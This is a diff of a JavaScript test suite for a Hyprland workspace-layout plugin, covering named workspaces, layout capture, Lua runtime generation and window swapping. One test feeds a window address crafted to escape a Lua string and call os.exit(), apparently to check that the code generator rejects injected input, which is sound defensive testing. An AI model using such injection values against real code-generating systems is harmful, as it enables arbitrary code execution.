 test("a full sync uses fresh compositor data instead of the QML monitor cache", () => {
   const sync = syncFixture()
@@ -3063,12 +3921,71 @@ test("named workspaces require an explicit workspace, monitor, or global claim",
   config.profiles[0].assignments["name:code"] = "master"
   assert.equal(Model.isWorkspaceManaged(config, "name:code", "DP-2"), true)
   delete config.profiles[0].assignments["name:code"]
+  config.profiles[0].fallback = "golden"
+  assert.equal(Model.isWorkspaceManaged(config, "name:code", "DP-2"), false)
   config.profiles[0].manageNamed = true
   assert.equal(Model.isWorkspaceManaged(config, "name:code", "DP-2"), true)
   config.profiles[0].assignments["name:code"] = "hyprland"
   assert.equal(Model.isWorkspaceManaged(Model.normalizeConfig(config), "name:code", "DP-1"), false)
   assert.equal(Model.normalizeProfile({ fallback: "scrolling" }, []).manageNamed, true)
   assert.equal(Model.normalizeProfile({ fallback: "scrolling", manageNamed: false }, []).manageNamed, false)
+})
+
+test("a numbered workspace gets its own layout back when the plugin lets go", { skip: !luaAvailable }, () => {
+  const claimed = Model.defaultConfig()
+  claimed.profiles[0].assignments = { 2: "focus", 3: "focus", 4: "golden" }
+  const output = runLua([
+    lua_prelude(),
+    // 2 is open and scrolls, 3 does not exist yet, 4 still has a layout from an
+    // earlier run of this plugin, which is no answer to what came before.
+    "LIVE = { ['2'] = { id = 2, name = '2', tiled_layout = 'scrolling' },",
+    "  ['4'] = { id = 4, name = '4', tiled_layout = 'lua:omarchy-wsl-even' } }",
+    "RULES = {}",
+    "hl.get_config = function() return 'master' end",
+    "hl.get_workspace = function(ws) return LIVE[ws] end",
+    "hl.workspace_rule = function(spec)",
+    "  RULES[spec.workspace] = spec.layout",
+    "  if LIVE[spec.workspace] then LIVE[spec.workspace].tiled_layout = spec.layout end",
+    "end",
+    Model.evalPayload(Model.generateLua(claimed, [2, 4])),
+    "assert(RULES['2'] == 'lua:omarchy-wsl-focus' and RULES['1'] == nil)",
+    Model.evalPayload(Model.generateLua(claimed, [2, 3, 4])),
+    Model.evalPayload(Model.generateLua(Model.defaultConfig(), [2, 3, 4])),
+    "print(RULES['2'], RULES['3'], RULES['4'], next(W and W.owned or _G.__omarchy_wsl.owned))"
+  ].join("\n"))
+  assert.equal(output.trim().split(/\s+/).join(" "), "scrolling master master nil")
+})
+
+test("a layout tiles a workspace again that Omarchy floats", { skip: !luaAvailable }, () => {
+  const state = fs.mkdtempSync(path.join(require("node:os").tmpdir(), "wsl-state-"))
+  try {
+    const dir = path.join(state, "omarchy", "workspace-layouts")
+    fs.mkdirSync(dir, { recursive: true })
+    const save = (name, text) => fs.writeFileSync(path.join(dir, name + ".lua"), text)
+    const config = Model.defaultConfig()
+    config.profiles[0].assignments = { 2: "focus", 3: "focus", 4: "focus" }
+    const claim = (twice, released = []) => {
+      const lua = Model.evalPayload(Model.generateLua(config, [2, 3, 4]))
+      const source = [lua_prelude(), "MODES = {}",
+        "o = { workspace_mode = function(spec) MODES[#MODES + 1] = spec.workspace .. '=' .. spec.mode end }",
+        lua, Model.letGoLua(released), twice ? lua : "", "table.sort(MODES); print(table.concat(MODES, ' '))"].join("\n")
+      const run = childProcess.spawnSync("lua", ["-"], { input: source, encoding: "utf8",
+        env: Object.assign({}, process.env, { XDG_STATE_HOME: state }) })
+      assert.equal(run.status, 0, run.stderr)
+      return run.stdout.trim()
+    }
+    save("2", 'o.workspace_mode({ workspace = "2", mode = "floating" })\n')
+    save("3", 'o.workspace_mode({ workspace = "3", mode = "scrolling" })\n')
+    // Once, when the claim is new. A later sync leaves the windows alone.
+    assert.equal(claim(true), "2=dwindle")
+    // Super+L took the workspace in between, so this is a new claim.
+    assert.equal(claim(true, ["2"]), "2=dwindle 2=dwindle")
+    // Omarchy can also float every workspace that has no mode of its own.
+    save("default", 'o.workspace_mode({ default = "floating" })\n')
+    assert.equal(claim(false), "2=dwindle 4=dwindle")
+  } finally {
+    fs.rmSync(state, { recursive: true, force: true })
+  }
 })
 
 test("a named workspace release restores its previous layout without replacing a foreign choice", { skip: !luaAvailable }, () => {
@@ -3096,6 +4013,94 @@ test("a named workspace release restores its previous layout without replacing a
     "assert(WORKSPACE.tiled_layout == 'scrolling'); print('ok')"
   ].join("\n"))
   assert.equal(output.trim(), "ok")
+})
+
+test("a named workspace without an id is known by its address, not by its shown name", () => {
+  // Hyprland 0.57 gives a named workspace no id. A rename changes `name` only.
+  // Rules and dispatchers keep taking the address.
+  const renamed = { address: "code", id: null, type: "normal", name: "dev" }
+  assert.equal(Model.workspaceKey(renamed), "name:code")
+  assert.equal(Model.workspaceKey({ address: "code", type: "normal", name: "dev" }), "name:code")
+  // Quickshell writes -1 for the id that is not there.
+  assert.equal(Model.workspaceKey({ address: "code", id: -1, name: "dev" }), "name:code")
+  // A numbered workspace with a name of its own keeps its number.
+  assert.equal(Model.workspaceKey({ address: "4", id: 4, type: "normal", name: "mail" }), "4")
+  // Older releases: a negative id, and the name is the selector.
+  assert.equal(Model.workspaceKey({ id: -1337, name: "dev" }), "name:dev")
+  assert.equal(Model.workspaceKey({ address: "", id: -1337, name: "dev" }), "name:dev")
+  // A special workspace has no layout of its own to give, in either form.
+  assert.equal(Model.workspaceKey({ address: "special:magic", id: null, type: "special", name: "special:magic" }), null)
+  assert.equal(Model.workspaceKey({ address: "special:magic", id: -1, name: "special:magic" }), null)
+  assert.equal(Model.workspaceKey({ id: -99, name: "special:magic" }), null)
+  // Quickshell lists workspace 1 before it knows that its id is 1.
+  assert.equal(Model.workspaceKey({ address: "", id: -1, name: "1" }), null)
+  assert.equal(Model.workspaceKey({ address: "", id: null, name: "" }), null)
+
+  const live = [
+    { address: "1", id: 1, name: "1", monitor: "DP-1", tiledLayout: "dwindle" },
+    Object.assign({ monitor: "DP-1", tiledLayout: "lua:omarchy-wsl-focus" }, renamed),
+    { address: "chat", id: null, type: "normal", name: "dev", monitor: "DP-2", tiledLayout: "master" }
+  ]
+  const snapshot = Model.workspaceSnapshot(live)
+  assert.deepEqual(snapshot.ids, ["1", "name:code", "name:chat"])
+  assert.deepEqual(snapshot.monitors, { 1: "DP-1", "name:code": "DP-1", "name:chat": "DP-2" })
+  assert.equal(snapshot.layouts["name:code"], "focus")
+  // Two of them do not collide, and a rename moves nothing in the document.
+  assert.equal(Object.keys(snapshot.names).length, 3)
+  const before = Model.workspaceSnapshot([Object.assign({}, live[1], { name: "code" }), live[2]])
+  assert.deepEqual(Model.workspaceRenames(before.names, Model.workspaceSnapshot(live.slice(1)).names), {})
+
+  // The label is the name that Hyprland shows.
+  const names = Model.workspaceShownNames(live)
+  assert.deepEqual(names, { "name:code": "dev", "name:chat": "dev" })
+  assert.equal(Model.workspaceDisplayLabel("name:code", { names }), "dev")
+  assert.equal(Model.workspaceDisplayLabel("name:code", {}), "code")
+  assert.equal(Model.workspaceDisplayLabel("4", { names }), "4")
+})
+
+test("windows on a workspace without an id are counted where they are", () => {
+  const at = (cls, workspace) => ({ class: cls, mapped: true, address: "0x" + cls.length, workspace,
+    at: [0, 0], size: [10, 10] })
+  const code = { address: "code", type: "normal", name: "dev" }
+  const clients = [at("a", { address: "1", id: 1, name: "1" }), at("bb", code), at("ccc", code),
+    at("dddd", { address: "special:magic", type: "special", name: "special:magic" })]
+  const state = Model.clientSnapshot(clients)
+  assert.deepEqual(state.counts, { 1: 1, "name:code": 2 })
+  assert.deepEqual(state.windows["name:code"], { bb: 1, ccc: 1 })
+  assert.equal(state.apps.includes("dddd"), false)
+  assert.notEqual(Model.captureClients(clients, "name:code"), null)
+})
+
+test("the Lua that reads a live workspace works without an id", { skip: !luaAvailable }, () => {
+  const live = [
+    "NAMED = setmetatable({ name = 'dev', addressable_name = 'code', special = false, tiled_layout = 'master' }, {})",
+    "OLD = setmetatable({ id = -1337, name = 'dev', special = false }, { __index = function(_, key) error('no field ' .. key) end })",
+    "MAGIC = { name = 'special:magic', addressable_name = 'special:magic', special = true }"
+  ].join("\n")
+  // The runtime places windows and restores groups by this key.
+  const runtime = runLua([
+    lua_prelude(), live, Model.LUA_RUNTIME,
+    "W.slots = { ['name:code'] = { firefox = { 2 } }, ['name:dev'] = { foot = { 2 } } }",
+    "local function pick(class, ws)",
+    "  local out = W.assign({ { window = { class = class, workspace = ws } }, { window = { class = 'x', workspace = ws } } }, 2)",
+    "  return out[1] .. ',' .. out[2]",
+    "end",
+    "print(pick('firefox', NAMED) .. ' ' .. pick('foot', OLD) .. ' ' .. pick('firefox', MAGIC))"
+  ].join("\n"))
+  assert.equal(runtime.trim(), "2,1 2,1 1,2")
+
+  // The one-shot that takes a tab group apart runs without the runtime.
+  const ungroup = runLua([
+    lua_prelude(), live,
+    "TOGGLED = 0",
+    "hl.dsp.group = { toggle = function(spec) return spec end }",
+    "hl.dispatch = function(spec) TOGGLED = TOGGLED + 1 end",
+    "local group = { members = { { class = 'mail' }, { class = 'mail' } } }",
+    "hl.get_windows = function() return { { class = 'mail', workspace = NAMED, group = group }, { class = 'mail', workspace = MAGIC, group = { members = {} } } } end",
+    Model.evalPayload(Model.ungroupAppLua("mail", "name:code")),
+    "print(TOGGLED)"
+  ].join("\n"))
+  assert.equal(ungroup.trim(), "1")
 })
 
 test("a named workspace Hyprland reports without an id still gets its layout", { skip: !luaAvailable }, () => {
@@ -3142,8 +4147,8 @@ test("workspace name swaps move assignments, pins and login marks across all pro
 test("custom launch commands use distinct classes without replacing another profile pin", () => {
   const config = Model.defaultConfig()
   const first = Model.editedPin(config, "", "browser-work", "name:work", "1",
-    "browser --class=browser-work --user-data-dir='$HOME/work profile'", "Work browser", 0)
-  const second = Model.editedPin(first, "", "browser-personal", "3", "2", "browser --class=browser-personal", "Personal", 0)
+    "browser --class=browser-work --user-data-dir='$HOME/work profile'", "Work browser", 0, true)
+  const second = Model.editedPin(first, "", "browser-personal", "3", "2", "browser --class=browser-personal", "Personal", 0, true)
   assert.equal(Model.pinEntries(second).length, 2)
   assert.equal(Model.missingApps(second, "name:work", [], {})[0].command,
     "browser --class=browser-work --user-data-dir='$HOME/work profile'")
@@ -3183,6 +4188,143 @@ function groupedClients() {
     mapped: true, floating: false, hidden: index !== 2 }))
 }
 
+// The windows that Hyprland reports when a layout has these places: whole pixels,
+// with the gaps and the borders of Omarchy taken off.
+const captureArea = { x: 0, y: 26, w: 1440, h: 874 }
+function windowsIn(rects, classes) {
+  return rects.map((rect, index) => {
+    const inset = side => (side ? 10 : 5) + 2
+    const x0 = Math.round(captureArea.x + rect.x * captureArea.w + inset(rect.x < 0.001))
+    const y0 = Math.round(captureArea.y + rect.y * captureArea.h + inset(rect.y < 0.001))
+    const x1 = Math.round(captureArea.x + (rect.x + rect.w) * captureArea.w - inset(rect.x + rect.w > 0.999))
+    const y1 = Math.round(captureArea.y + (rect.y + rect.h) * captureArea.h - inset(rect.y + rect.h > 0.999))
+    return { class: classes ? classes[index] : "app" + index, address: "0x" + (index + 1).toString(16),
+      x: x0, y: y0, w: x1 - x0, h: y1 - y0 }
+  })
+}
+
+// The largest distance between a window and the place that the capture gives it.
+function captureDistance(rects) {
+  const shot = Model.captureLayout(windowsIn(rects), captureArea)
+  const places = Model.slotRects(shot.layout, rects.length)
+  return Math.max(...rects.map((rect, index) => {
+    const place = places[shot.windows.indexOf("0x" + (index + 1).toString(16))]
+    assert.deepEqual(shot.pins["app" + index], [places.indexOf(place) + 1])
+    return Math.max(...["x", "y", "w", "h"].map(side => Math.abs(place[side] - rect[side])))
+  }))
+}
+
+// What Hyprland's own layout does: each new window halves the last one.
+function dwindleRects(count) {
+  const out = [{ x: 0, y: 0, w: 1, h: 1 }]
+  while (out.length < count) {
+    const last = out[out.length - 1]
+    if (last.w * captureArea.w >= last.h * captureArea.h) {
+      last.w /= 2
+      out.push({ x: last.x + last.w, y: last.y, w: last.w, h: last.h })
+    } else {
+      last.h /= 2
+      out.push({ x: last.x, y: last.y + last.h, w: last.w, h: last.h })
+    }
+  }
+  return out
+}
+
+test("a capture of each layout gives the same places back", () => {
+  let checked = 0
+  for (const layout of Model.defaultConfig().layouts) {
+    for (let count = 1; count <= 8; count++) {
+      const rects = Model.slotRects(layout, count)
+      // A layout that holds places open leaves a part of the screen free.
+      if (rects.reduce((sum, rect) => sum + rect.w * rect.h, 0) < 0.99) continue
+      assert.ok(captureDistance(rects) < 0.001, layout.name + " with " + count + " windows")
+      checked++
+    }
+  }
+  assert.ok(checked > 60)
+})
+
+test("a capture of dwindle is exact up to 4 windows, and close after that", () => {
+  for (let count = 1; count <= 4; count++) assert.ok(captureDistance(dwindleRects(count)) < 0.001, count + " windows")
+  const four = Model.captureLayout(windowsIn(dwindleRects(4)), captureArea).layout
+  assert.deepEqual(four.weights, [50, 50])
+  assert.deepEqual(four.cells, [[100], [50, { weight: 50, parts: [50, 50] }]])
+  // One cut more than a layout can hold. The last two stand next to each other.
+  const five = Model.captureLayout(windowsIn(dwindleRects(5)), captureArea)
+  assert.deepEqual(five.layout.cells, [[100], [50, { weight: 50, parts: [50, 25, 25] }]])
+  assert.deepEqual(five.windows, ["0x1", "0x2", "0x3", "0x4", "0x5"])
+})
+
+test("a capture keeps a size that is not round and a split that is not straight", () => {
+  const layout = { weights: [57, 43], cells: [[30, 70], [31, 69]], underfill: "hold" }
+  assert.ok(captureDistance(Model.slotRects(layout, 4)) < 0.004)
+  assert.deepEqual(Model.captureLayout(windowsIn(Model.slotRects({ weights: [55, 45] }, 2)), captureArea).layout.weights, [55, 45])
+  // Windows around a middle one: no line separates them. Each still gets a place.
+  const wheel = [{ x: 0, y: 0, w: 0.66, h: 0.33 }, { x: 0.66, y: 0, w: 0.34, h: 0.66 },
+    { x: 0.34, y: 0.66, w: 0.66, h: 0.34 }, { x: 0, y: 0.33, w: 0.34, h: 0.67 }, { x: 0.34, y: 0.33, w: 0.32, h: 0.33 }]
+  const shot = Model.captureLayout(windowsIn(wheel), captureArea)
+  assert.equal(Model.totalCells(shot.layout.cells), 5)
+  assert.deepEqual(shot.windows.slice().sort(), ["0x1", "0x2", "0x3", "0x4", "0x5"])
+})
+
+test("a capture gives the 8 places to the largest windows", () => {
+  const rects = Model.slotRects({ kind: "grid" }, 9).concat()
+  rects[8] = { x: rects[8].x, y: rects[8].y, w: rects[8].w / 2, h: rects[8].h }
+  const shot = Model.captureLayout(windowsIn(rects), captureArea)
+  assert.equal(Model.totalCells(shot.layout.cells), 8)
+  assert.equal(shot.windows.length, 8)
+  assert.equal(shot.pins.app8, undefined)
+})
+
+test("a capture knows which of two windows of one app is where", () => {
+  const rects = Model.slotRects({ weights: [100 / 3, 100 / 3, 100 / 3] }, 3)
+  const shot = Model.captureLayout(windowsIn(rects, ["foot", "note", "foot"]), captureArea)
+  assert.deepEqual(shot.pins, { foot: [1, 3], note: [2] })
+  assert.deepEqual(shot.windows, ["0x1", "0x2", "0x3"])
+  assert.equal(Model.arrangeWindowsLua(3, shot.windows),
+    'local W = _G.__omarchy_wsl\nif W and W.arrange then W.arrange("3", { "0x1", "0x2", "0x3" }) end')
+  assert.equal(Model.arrangeWindowsLua(3, ["0x1"]), "", "one window has nothing to trade")
+  assert.equal(Model.arrangeWindowsLua(3, ["0x1", '") os.exit() --']), "")
+  assert.equal(Model.arrangeWindowsLua("special:x", ["0x1", "0x2"]), "")
+})
+
+test("a capture reads the free part of a scaled and of a turned monitor", () => {
+  const monitors = [
+    { id: 0, x: 0, y: 0, width: 2880, height: 1800, scale: 2, transform: 0, reserved: [0, 26, 0, 0] },
+    { id: 1, x: 1440, y: 0, width: 2560, height: 1440, scale: 1, transform: 1, reserved: [0, 26, 0, 0] }
+  ]
+  const client = (id, monitor, at, size) => ({ class: "app" + id, address: "0x" + id, monitor, at, size,
+    workspace: { id: monitor + 1, name: String(monitor + 1) } })
+  const flat = [client(1, 0, [12, 38], [701, 850]), client(2, 0, [727, 38], [701, 850])]
+  assert.deepEqual(Model.captureClients(flat, 1, monitors).layout.weights, [50, 50])
+  const tall = [client(1, 1, [1452, 38], [1416, 1248]), client(2, 1, [1452, 1300], [1416, 1248])]
+  const shot = Model.captureClients(tall, 2, monitors)
+  assert.equal(shot.layout.orientation, "rows")
+  assert.deepEqual(shot.layout.weights, [50, 50])
+  // Without the monitors, the box around the windows counts as the screen.
+  assert.deepEqual(Model.captureClients(flat, 1).layout.weights, [50, 50])
+  assert.equal(Model.captureClients([], 1, monitors), null)
+})
+
+test("the runtime trades only the windows that are not in their place", { skip: !luaAvailable }, () => {
+  runLua(`${lua_prelude()}
+local swaps = {}
+hl.dispatch = function(action) swaps[#swaps + 1] = action end
+hl.dsp.window = hl.dsp.window or {}
+hl.dsp.window.swap = function(args) return args.window .. ">" .. args.target end
+${Model.LUA_RUNTIME}
+W.windows = { ["3"] = { "0xa", "0xb", "0xc", "0xd" } }
+${Model.arrangeWindowsLua(3, ["0xa", "0xb", "0xc", "0xd"])}
+assert(#swaps == 0, "nothing to do")
+${Model.arrangeWindowsLua(3, ["0xd", "0xb", "0xa", "0xc"])}
+assert(table.concat(swaps, " ") == "address:0xa>address:0xd address:0xc>address:0xa", table.concat(swaps, " "))
+swaps = {}
+${Model.arrangeWindowsLua(4, ["0xa", "0xb"])}
+${Model.arrangeWindowsLua(3, ["0xa", "0xf"])}
+assert(#swaps == 0, "a workspace without a record, and a window that is gone")
+`)
+})
+
 test("capture and canvas count a group once while launch counts keep its members", () => {
   const clients = groupedClients()
   const state = Model.clientSnapshot(clients)
@@ -3206,7 +4348,7 @@ test("mixed groups keep one place without a false per-app group claim", () => {
 
 test("a grouped pin restores its member count and ignores floating dialogs", () => {
   const config = Model.normalizeConfig({ profiles: [{ name: "default", autostart: [2], pins: {
-    mail: { workspace: 2, slots: [1, 3], group: 4, command: "mail" }
+    mail: { workspace: 2, slots: [1, 3], group: 4, command: "mail", reviewed: true }
   } }] })
   const clients = groupedClients().slice(0, 2)
   clients.push({ class: "mail", workspace: { id: 2 }, mapped: true, floating: true })
@@ -3222,8 +4364,6 @@ test("place edits and class corrections preserve group metadata", () => {
   const pins = { mail: { workspace: "2", slots: [1], command: "mail", group: 4 } }
   const swapped = Model.swappedPins(pins, 2, 1, 2)
   assert.equal(swapped.mail.group, 4)
-  const moved = Model.movePlaceInto(Model.normalizeLayout({ weights: [50, 50] }), pins, 2, 1, 2, "bottom")
-  assert.equal(moved.pins.mail.group, 4)
   const state = { Model, config: Model.normalizeConfig({ profiles: [{ name: "default", pins }] }) }
   state.root = state
   const write = qmlFunction("Panel.qml", "writePin", state)
@@ -3430,19 +4570,11 @@ test("HyprlandSync waits for monitorBlocksLoaded, applies block owners, and Supe
   assert.equal(wsIds.includes("name:code"), true)
   assert.equal(state.workspaces.find(w => w.workspace === 122).monitor, "DP-2")
 
-  // Super+L toggle ignores floating mode and follows scrolling on high workspace IDs.
-  assert.deepEqual(
-    Model.parseOmarchyToggleFiles([
-      'o.workspace_mode({ workspace = "121", mode = "floating" })',
-      'o.workspace_mode({ workspace = "122", mode = "scrolling" })'
-    ].join("\n")),
-    [{ workspace: "122", layout: "scrolling" }]
-  )
-  const followed = Model.followOmarchyToggles(sync.config, [
-    { workspace: "122", layout: "scrolling", onlyBuiltins: true }
-  ], { workspaceMonitors: sync.liveWorkspaceMonitors })
-  // Workspace 122 inherits DP-2's custom monitor default, so startup onlyBuiltins does not clobber it.
-  assert.equal(followed, null)
+  // Super+L is read on high workspace IDs, with the mode names of newer releases.
+  const files = [121, 122].map((id) => "\u001e" + id + '\u001fnew\u001fo.workspace_mode({ workspace = "' + id + '", mode = "floating" })\n')
+  const followed = Model.followOmarchyToggles(sync.config, {},
+    Model.parseOmarchyToggleSnapshot(files.join("")), sync.liveWorkspaceMonitors)
+  assert.deepEqual(followed.profiles[0].assignments, { 121: "hyprland", 122: "hyprland" })
 
   // Swapping works cleanly on high workspace IDs (121 <-> 122).
   const swapCfg = Model.normalizeConfig({
@@ -3459,4 +4591,29 @@ test("HyprlandSync waits for monitorBlocksLoaded, applies block owners, and Supe
   assert.equal(swapped.profiles[0].pins.foot.workspace, "122")
   assert.match(Model.swapWorkspacesLua(121, 122), /hl\.get_workspace\(121\)/)
   assert.match(Model.swapWorkspacesLua(121, 122), /hl\.get_workspace\(122\)/)
+})
+
+test("a command finds a workspace by the name that the bar shows", () => {
+  const shown = { "name:code": "work", "name:mail": "mail" }
+  assert.equal(Model.namedWorkspaceKey("name:work", shown), "name:code")
+  assert.equal(Model.namedWorkspaceKey("work", shown), "name:code")
+  assert.equal(Model.namedWorkspaceKey("name:code", shown), "name:code", "the key of Hyprland works too")
+  assert.equal(Model.namedWorkspaceKey("name:new", shown), "name:new", "a workspace that is not open keeps its name")
+  assert.equal(Model.namedWorkspaceKey("3", shown), "3")
+  assert.equal(Model.namedWorkspaceKey("special:x", shown), null)
+  // The key of an open workspace comes before the shown name of another one.
+  assert.equal(Model.namedWorkspaceKey("name:code", { "name:code": "work", "name:old": "code" }), "name:code")
+  // Two workspaces show the same name. The command must not pick one of them.
+  assert.equal(Model.namedWorkspaceKey("name:x", { "name:a": "x", "name:b": "x" }), "name:x")
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", assignments: { "name:code": "focus" } }] })
+  assert.match(Model.statusLine(config, "name:code", "", shown), /^workspace work · Focus/)
+  assert.match(Model.statusLine(config, "name:code", ""), /^workspace code · Focus/)
+})
+
+test("the apps of a workspace are listed from the first place to the last", () => {
+  const app = (name, slots) => ({ name, slots })
+  const list = [app("mail", []), app("foot", [2, 3]), app("calc", [4]), app("nvim", [1]), app("notes", []), app("web", [2])]
+  assert.deepEqual(Model.inPlaceOrder(list).map(each => each.name), ["nvim", "foot", "web", "calc", "mail", "notes"])
+  assert.equal(list[0].name, "mail", "the list itself does not change")
+  assert.deepEqual(Model.inPlaceOrder([]), [])
 })
